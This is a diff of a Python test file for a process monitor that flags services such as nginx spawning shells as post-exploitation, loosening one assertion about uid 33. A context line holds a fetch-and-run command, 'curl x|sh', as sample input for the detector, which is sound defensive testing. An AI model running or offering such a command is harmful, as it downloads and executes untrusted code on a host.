@@ -31,7 +31,9 @@ def test_service_spawning_shell_is_post_exploitation(monitor):
     score, reason = monitor.classify(proc(20, "sh", "/usr/bin/dash", cmd="sh -c curl x|sh"), proc(10, "nginx", "/usr/sbin/nginx"))
     assert score == 95 and "post-exploitation" in reason and "nginx[10]" in reason
     # a service user counts even if the process name is unusual
-    assert monitor.classify(proc(21, "bash", "/usr/bin/bash"), proc(11, "my-app", "/opt/app", uid=33))[0] in (95, None)
+    # (whether uid 33 is a service user depends on the host's /etc/passwd: www-data on Debian, nobody-ish elsewhere)
+    found = monitor.classify(proc(21, "bash", "/usr/bin/bash"), proc(11, "my-app", "/opt/app", uid=33))
+    assert found is None or found[0] == 95
 
 
 def test_allowed_pairs_and_benign_children(monitor):
